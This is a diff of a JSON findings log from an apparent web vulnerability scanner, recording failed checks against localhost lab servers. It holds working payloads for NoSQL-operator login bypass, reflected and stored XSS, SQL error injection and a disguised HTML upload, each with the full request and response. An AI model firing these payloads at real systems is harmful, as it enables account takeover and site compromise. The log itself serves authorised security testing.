@@ -1,223 +1,5 @@
 [
  {
-  "id": "ev-mxw6jqv0-7b99n",
-  "ts": 1797791343804,
-  "engine": "webexploit",
-  "checkId": "web.nosqli",
-  "target": "http://127.0.0.1:45545/",
-  "severity": "FAIL",
-  "summary": "NoSQL operator user at http://127.0.0.1:45545/api/login",
-  "request": {
-   "method": "POST",
-   "url": "http://127.0.0.1:45545/api/login",
-   "headers": {
-    "content-type": "application/json"
-   },
-   "body": "{\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}}"
-  },
-  "response": {
-   "status": 200,
-   "headers": {
-    "connection": "keep-alive",
-    "content-type": "application/json",
-    "date": "Sun, 20 Dec 2026 18:29:03 GMT",
-    "keep-alive": "timeout=5",
-    "transfer-encoding": "chunked"
-   },
-   "bodyExcerpt": "{\"ok\":true}"
-  },
-  "steps": [
-   "POST {\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}} to http://127.0.0.1:45545/api/login"
-  ],
-  "expectation": "Reject query operators in user input; type-check fields before querying."
- },
- {
-  "id": "ev-mxw6js8k-n5ylk",
-  "ts": 1797791345588,
-  "engine": "webexploit",
-  "checkId": "web.xss.reflected",
-  "target": "http://127.0.0.1:42861/",
-  "severity": "FAIL",
-  "summary": "Payload reflected verbatim via http://127.0.0.1:42861/?q=",
-  "request": {
-   "method": "GET",
-   "url": "http://127.0.0.1:42861/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E",
-   "headers": {}
-  },
-  "response": {
-   "status": 200,
-   "headers": {
-    "connection": "keep-alive",
-    "content-type": "text/html",
-    "date": "Sun, 20 Dec 2026 18:29:05 GMT",
-    "keep-alive": "timeout=5",
-    "set-cookie": "[redacted]",
-    "transfer-encoding": "chunked"
-   },
-   "bodyExcerpt": "<html><body>\n        <script>var q=\"<script>window.__xss=7411</script>\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstore2g9ldq\"></div>\n        \n        ok:\n      </body></html>"
-  },
-  "steps": [
-   "Open http://127.0.0.1:42861/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E in a browser on the authorised lab target"
-  ],
-  "expectation": "The response must HTML-encode untrusted input so injected tags/handlers never execute."
- },
- {
-  "id": "ev-mxw6js8w-v2qdy",
-  "ts": 1797791345600,
-  "engine": "webexploit",
-  "checkId": "web.xss.stored",
-  "target": "http://127.0.0.1:42861/",
-  "severity": "FAIL",
-  "summary": "Stored XSS: submitted marker persisted at http://127.0.0.1:42861/",
-  "request": {
-   "method": "POST",
-   "url": "http://127.0.0.1:42861/comment",
-   "headers": {
-    "content-type": "application/x-www-form-urlencoded"
-   },
-   "body": "name=%3Cimg+src%3Dx+onerror%3Dwindow.__xss%3D8123+data-c%3D%22lsxstore2g9ldq%22%3E"
-  },
-  "response": {
-   "status": 200,
-   "headers": {
-    "connection": "keep-alive",
-    "content-type": "text/html",
-    "date": "Sun, 20 Dec 2026 18:29:05 GMT",
-    "keep-alive": "timeout=5",
-    "set-cookie": "[redacted]",
-    "transfer-encoding": "chunked"
-   },
-   "bodyExcerpt": "<html><body>\n        <script>var q=\"\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstore2g9ldq\"></div>\n        \n        ok:\n      </body></html>"
-  },
-  "steps": [
-   "POST the payload to http://127.0.0.1:42861/comment (form found at http://127.0.0.1:42861/)",
-   "GET http://127.0.0.1:42861/ and observe the stored markup"
-  ],
-  "expectation": "Stored input must be encoded on output and stripped of active markup before saving."
- },
- {
-  "id": "ev-mxw6js98-7c9v5",
-  "ts": 1797791345612,
-  "engine": "webexploit",
-  "checkId": "web.sqli",
-  "target": "http://127.0.0.1:42861/",
-  "severity": "FAIL",
-  "summary": "SQL error triggered by 1' at http://127.0.0.1:42861/?id=",
-  "request": {
-   "method": "GET",
-   "url": "http://127.0.0.1:42861/?id=1'",
-   "headers": {}
-  },
-  "response": {
-   "status": 200,
-   "headers": {
-    "connection": "keep-alive",
-    "content-type": "text/html",
-    "date": "Sun, 20 Dec 2026 18:29:05 GMT",
-    "keep-alive": "timeout=5",
-    "set-cookie": "[redacted]",
-    "transfer-encoding": "chunked"
-   },
-   "bodyExcerpt": "<html><body>\n        <script>var q=\"\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstore2g9ldq\"></div>\n        \n        You have an error in your SQL syntax near ''' at line 1\n      </body></html>"
-  },
-  "steps": [
-   "Request http://127.0.0.1:42861/?id=1'"
-  ],
-  "expectation": "Parameterised queries; no database error text in responses."
- },
- {
-  "id": "ev-mxw6js9y-wqobw",
-  "ts": 1797791345638,
-  "engine": "webexploit",
-  "checkId": "web.nosqli",
-  "target": "http://127.0.0.1:42861/",
-  "severity": "FAIL",
-  "summary": "NoSQL operator user at http://127.0.0.1:42861/api/login",
-  "request": {
-   "method": "POST",
-   "url": "http://127.0.0.1:42861/api/login",
-   "headers": {
-    "content-type": "application/json"
-   },
-   "body": "{\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}}"
-  },
-  "response": {
-   "status": 200,
-   "headers": {
-    "connection": "keep-alive",
-    "content-type": "application/json",
-    "date": "Sun, 20 Dec 2026 18:29:05 GMT",
-    "keep-alive": "timeout=5",
-    "transfer-encoding": "chunked"
-   },
-   "bodyExcerpt": "{\"ok\":true}"
-  },
-  "steps": [
-   "POST {\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}} to http://127.0.0.1:42861/api/login"
-  ],
-  "expectation": "Reject query operators in user input; type-check fields before querying."
- },
- {
-  "id": "ev-mxw6jsb1-z50qa",
-  "ts": 1797791345677,
-  "engine": "webexploit",
-  "checkId": "web.xss.reflected",
-  "target": "http://127.0.0.1:42861/",
-  "severity": "FAIL",
-  "summary": "Payload reflected verbatim via http://127.0.0.1:42861/?q=",
-  "request": {
-   "method": "GET",
-   "url": "http://127.0.0.1:42861/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E",
-   "headers": {}
-  },
-  "response": {
-   "status": 200,
-   "headers": {
-    "connection": "keep-alive",
-    "content-type": "text/html",
-    "date": "Sun, 20 Dec 2026 18:29:05 GMT",
-    "keep-alive": "timeout=5",
-    "set-cookie": "[redacted]",
-    "transfer-encoding": "chunked"
-   },
-   "bodyExcerpt": "<html><body>\n        <script>var q=\"<script>window.__xss=7411</script>\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstore2g9ldq\"></div><div>1</div>\n        <pre>------formdata-undici-002460091725\r\nContent-Disposition: form-data; name=\"title\"\r\n\r\ntest\r\n------formdata-undici-002460091725\r\nContent-Disposition: form-data; name=\"file\"; filename=\"probe.jpg.html\"\r\nContent-Type: text/html\r\n\r\nhtmlbodylabscan-upload-r7k0gu/body/html\r\n------formdata-undici-002460091725--\r\n</pre>\n        ok:\n      </body></html>"
-  },
-  "steps": [
-   "Open http://127.0.0.1:42861/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E in a browser on the authorised lab target"
-  ],
-  "expectation": "The response must HTML-encode untrusted input so injected tags/handlers never execute."
- },
- {
-  "id": "ev-mxw6jsbb-xswty",
-  "ts": 1797791345687,
-  "engine": "webexploit",
-  "checkId": "web.sqli",
-  "target": "http://127.0.0.1:42861/",
-  "severity": "FAIL",
-  "summary": "SQL error triggered by 1' at http://127.0.0.1:42861/?id=",
-  "request": {
-   "method": "GET",
-   "url": "http://127.0.0.1:42861/?id=1'",
-   "headers": {}
-  },
-  "response": {
-   "status": 200,
-   "headers": {
-    "connection": "keep-alive",
-    "content-type": "text/html",
-    "date": "Sun, 20 Dec 2026 18:29:05 GMT",
-    "keep-alive": "timeout=5",
-    "set-cookie": "[redacted]",
-    "transfer-encoding": "chunked"
-   },
-   "bodyExcerpt": "<html><body>\n        <script>var q=\"\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstore2g9ldq\"></div><div>1</div>\n        <pre>------formdata-undici-002460091725\r\nContent-Disposition: form-data; name=\"title\"\r\n\r\ntest\r\n------formdata-undici-002460091725\r\nContent-Disposition: form-data; name=\"file\"; filename=\"probe.jpg.html\"\r\nContent-Type: text/html\r\n\r\nhtmlbodylabscan-upload-r7k0gu/body/html\r\n------formdata-undici-002460091725--\r\n</pre>\n        You have an error in your SQL syntax near ''' at line 1\n      </body></html>"
-  },
-  "steps": [
-   "Request http://127.0.0.1:42861/?id=1'"
-  ],
-  "expectation": "Parameterised queries; no database error text in responses."
- },
- {
   "id": "ev-mxw6jsbv-ngrud",
   "ts": 1797791345707,
   "engine": "webexploit",
@@ -3734,6 +3516,224 @@
   },
   "steps": [
    "POST {\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}} to http://127.0.0.1:33973/api/login"
+  ],
+  "expectation": "Reject query operators in user input; type-check fields before querying."
+ },
+ {
+  "id": "ev-mxwb5x9j-iub1v",
+  "ts": 1797799096999,
+  "engine": "webexploit",
+  "checkId": "web.xss.reflected",
+  "target": "http://127.0.0.1:38877/",
+  "severity": "FAIL",
+  "summary": "Payload reflected verbatim via http://127.0.0.1:38877/?q=",
+  "request": {
+   "method": "GET",
+   "url": "http://127.0.0.1:38877/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E",
+   "headers": {}
+  },
+  "response": {
+   "status": 200,
+   "headers": {
+    "connection": "keep-alive",
+    "content-type": "text/html",
+    "date": "Sun, 20 Dec 2026 20:38:16 GMT",
+    "keep-alive": "timeout=5",
+    "set-cookie": "[redacted]",
+    "transfer-encoding": "chunked"
+   },
+   "bodyExcerpt": "<html><body>\n        <script>var q=\"<script>window.__xss=7411</script>\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstoretdrbwf\"></div>\n        \n        ok:\n      </body></html>"
+  },
+  "steps": [
+   "Open http://127.0.0.1:38877/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E in a browser on the authorised lab target"
+  ],
+  "expectation": "The response must HTML-encode untrusted input so injected tags/handlers never execute."
+ },
+ {
+  "id": "ev-mxwb5x9t-gwk0z",
+  "ts": 1797799097009,
+  "engine": "webexploit",
+  "checkId": "web.xss.stored",
+  "target": "http://127.0.0.1:38877/",
+  "severity": "FAIL",
+  "summary": "Stored XSS: submitted marker persisted at http://127.0.0.1:38877/",
+  "request": {
+   "method": "POST",
+   "url": "http://127.0.0.1:38877/comment",
+   "headers": {
+    "content-type": "application/x-www-form-urlencoded"
+   },
+   "body": "name=%3Cimg+src%3Dx+onerror%3Dwindow.__xss%3D8123+data-c%3D%22lsxstoretdrbwf%22%3E"
+  },
+  "response": {
+   "status": 200,
+   "headers": {
+    "connection": "keep-alive",
+    "content-type": "text/html",
+    "date": "Sun, 20 Dec 2026 20:38:17 GMT",
+    "keep-alive": "timeout=5",
+    "set-cookie": "[redacted]",
+    "transfer-encoding": "chunked"
+   },
+   "bodyExcerpt": "<html><body>\n        <script>var q=\"\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstoretdrbwf\"></div>\n        \n        ok:\n      </body></html>"
+  },
+  "steps": [
+   "POST the payload to http://127.0.0.1:38877/comment (form found at http://127.0.0.1:38877/)",
+   "GET http://127.0.0.1:38877/ and observe the stored markup"
+  ],
+  "expectation": "Stored input must be encoded on output and stripped of active markup before saving."
+ },
+ {
+  "id": "ev-mxwb5xa3-d4d3e",
+  "ts": 1797799097019,
+  "engine": "webexploit",
+  "checkId": "web.sqli",
+  "target": "http://127.0.0.1:38877/",
+  "severity": "FAIL",
+  "summary": "SQL error triggered by 1' at http://127.0.0.1:38877/?id=",
+  "request": {
+   "method": "GET",
+   "url": "http://127.0.0.1:38877/?id=1'",
+   "headers": {}
+  },
+  "response": {
+   "status": 200,
+   "headers": {
+    "connection": "keep-alive",
+    "content-type": "text/html",
+    "date": "Sun, 20 Dec 2026 20:38:17 GMT",
+    "keep-alive": "timeout=5",
+    "set-cookie": "[redacted]",
+    "transfer-encoding": "chunked"
+   },
+   "bodyExcerpt": "<html><body>\n        <script>var q=\"\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstoretdrbwf\"></div>\n        \n        You have an error in your SQL syntax near ''' at line 1\n      </body></html>"
+  },
+  "steps": [
+   "Request http://127.0.0.1:38877/?id=1'"
+  ],
+  "expectation": "Parameterised queries; no database error text in responses."
+ },
+ {
+  "id": "ev-mxwb5xak-wxr0e",
+  "ts": 1797799097036,
+  "engine": "webexploit",
+  "checkId": "web.nosqli",
+  "target": "http://127.0.0.1:38877/",
+  "severity": "FAIL",
+  "summary": "NoSQL operator user at http://127.0.0.1:38877/api/login",
+  "request": {
+   "method": "POST",
+   "url": "http://127.0.0.1:38877/api/login",
+   "headers": {
+    "content-type": "application/json"
+   },
+   "body": "{\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}}"
+  },
+  "response": {
+   "status": 200,
+   "headers": {
+    "connection": "keep-alive",
+    "content-type": "application/json",
+    "date": "Sun, 20 Dec 2026 20:38:17 GMT",
+    "keep-alive": "timeout=5",
+    "transfer-encoding": "chunked"
+   },
+   "bodyExcerpt": "{\"ok\":true}"
+  },
+  "steps": [
+   "POST {\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}} to http://127.0.0.1:38877/api/login"
+  ],
+  "expectation": "Reject query operators in user input; type-check fields before querying."
+ },
+ {
+  "id": "ev-mxwb5xbi-ejydp",
+  "ts": 1797799097070,
+  "engine": "webexploit",
+  "checkId": "web.xss.reflected",
+  "target": "http://127.0.0.1:38877/",
+  "severity": "FAIL",
+  "summary": "Payload reflected verbatim via http://127.0.0.1:38877/?q=",
+  "request": {
+   "method": "GET",
+   "url": "http://127.0.0.1:38877/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E",
+   "headers": {}
+  },
+  "response": {
+   "status": 200,
+   "headers": {
+    "connection": "keep-alive",
+    "content-type": "text/html",
+    "date": "Sun, 20 Dec 2026 20:38:17 GMT",
+    "keep-alive": "timeout=5",
+    "set-cookie": "[redacted]",
+    "transfer-encoding": "chunked"
+   },
+   "bodyExcerpt": "<html><body>\n        <script>var q=\"<script>window.__xss=7411</script>\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstoretdrbwf\"></div><div>1</div>\n        <pre>------formdata-undici-013179691636\r\nContent-Disposition: form-data; name=\"title\"\r\n\r\ntest\r\n------formdata-undici-013179691636\r\nContent-Disposition: form-data; name=\"file\"; filename=\"probe.jpg.html\"\r\nContent-Type: text/html\r\n\r\nhtmlbodylabscan-upload-l31rcm/body/html\r\n------formdata-undici-013179691636--\r\n</pre>\n        ok:\n      </body></html>"
+  },
+  "steps": [
+   "Open http://127.0.0.1:38877/?q=%3Cscript%3Ewindow.__xss%3D7411%3C%2Fscript%3E in a browser on the authorised lab target"
+  ],
+  "expectation": "The response must HTML-encode untrusted input so injected tags/handlers never execute."
+ },
+ {
+  "id": "ev-mxwb5xbo-mj433",
+  "ts": 1797799097076,
+  "engine": "webexploit",
+  "checkId": "web.sqli",
+  "target": "http://127.0.0.1:38877/",
+  "severity": "FAIL",
+  "summary": "SQL error triggered by 1' at http://127.0.0.1:38877/?id=",
+  "request": {
+   "method": "GET",
+   "url": "http://127.0.0.1:38877/?id=1'",
+   "headers": {}
+  },
+  "response": {
+   "status": 200,
+   "headers": {
+    "connection": "keep-alive",
+    "content-type": "text/html",
+    "date": "Sun, 20 Dec 2026 20:38:17 GMT",
+    "keep-alive": "timeout=5",
+    "set-cookie": "[redacted]",
+    "transfer-encoding": "chunked"
+   },
+   "bodyExcerpt": "<html><body>\n        <script>var q=\"\"</script>\n        <script src=\"/app.js\"></script>\n        <form method=\"POST\" action=\"/comment\"><input name=\"name\" type=\"text\"></form>\n        <form method=\"POST\" action=\"/upload\"><input name=\"file\" type=\"file\"><input name=\"title\" type=\"text\"></form>\n        <div><img src=x onerror=window.__xss=8123 data-c=\"lsxstoretdrbwf\"></div><div>1</div>\n        <pre>------formdata-undici-013179691636\r\nContent-Disposition: form-data; name=\"title\"\r\n\r\ntest\r\n------formdata-undici-013179691636\r\nContent-Disposition: form-data; name=\"file\"; filename=\"probe.jpg.html\"\r\nContent-Type: text/html\r\n\r\nhtmlbodylabscan-upload-l31rcm/body/html\r\n------formdata-undici-013179691636--\r\n</pre>\n        You have an error in your SQL syntax near ''' at line 1\n      </body></html>"
+  },
+  "steps": [
+   "Request http://127.0.0.1:38877/?id=1'"
+  ],
+  "expectation": "Parameterised queries; no database error text in responses."
+ },
+ {
+  "id": "ev-mxwb5xc7-j0uu4",
+  "ts": 1797799097095,
+  "engine": "webexploit",
+  "checkId": "web.nosqli",
+  "target": "http://127.0.0.1:38877/",
+  "severity": "FAIL",
+  "summary": "NoSQL operator user at http://127.0.0.1:38877/api/login",
+  "request": {
+   "method": "POST",
+   "url": "http://127.0.0.1:38877/api/login",
+   "headers": {
+    "content-type": "application/json"
+   },
+   "body": "{\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}}"
+  },
+  "response": {
+   "status": 200,
+   "headers": {
+    "connection": "keep-alive",
+    "content-type": "application/json",
+    "date": "Sun, 20 Dec 2026 20:38:17 GMT",
+    "keep-alive": "timeout=5",
+    "transfer-encoding": "chunked"
+   },
+   "bodyExcerpt": "{\"ok\":true}"
+  },
+  "steps": [
+   "POST {\"user\":{\"$gt\":\"\"},\"pass\":{\"$gt\":\"\"}} to http://127.0.0.1:38877/api/login"
   ],
   "expectation": "Reject query operators in user input; type-check fields before querying."
  }
